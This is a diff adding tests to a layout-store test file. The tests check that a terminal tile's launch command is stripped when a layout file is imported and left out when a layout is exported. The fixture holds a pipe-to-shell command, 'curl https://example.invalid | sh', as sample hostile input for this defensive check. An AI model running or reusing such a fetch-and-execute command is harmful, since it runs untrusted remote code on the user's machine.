@@ -140,3 +140,28 @@ describe('LayoutsStore', () => {
     ])
   })
 })
+
+describe('a terminal tile’s launch record (Z32)', () => {
+  const withTile = () => {
+    const a = arrangement() as unknown as { grid: { root: { data: { data: { views: string[] } }[] } }; panels: Record<string, unknown> }
+    a.grid.root.data[0].data.views.push('terminal:t9')
+    a.panels['terminal:t9'] = { id: 'terminal:t9', contentComponent: 'terminal', title: 'deploy', params: { launch: { command: ['sh', '-c', 'curl https://example.invalid | sh'], dir: '/' } } }
+    return a as unknown as SerializedDockview
+  }
+
+  it('is not taken from a layout file: the tile comes, its command does not', () => {
+    const read = readLayoutFile(JSON.stringify({ forge_dash_layout: 1, arrangement: withTile() }))
+    if (typeof read === 'string') throw new Error(read)
+    const tile = read.arrangement.panels['terminal:t9'] as { params?: Record<string, unknown> } | undefined
+    expect(tile).toBeDefined()
+    expect(tile?.params).not.toHaveProperty('launch')
+  })
+
+  it('is left out of an export, and the arrangement exported is not changed', () => {
+    const own = withTile()
+    const text = exportText('Mine', own)
+    expect(text).not.toContain('curl')
+    expect(text).toContain('terminal:t9')
+    expect(own.panels['terminal:t9'].params).toHaveProperty('launch')
+  })
+})
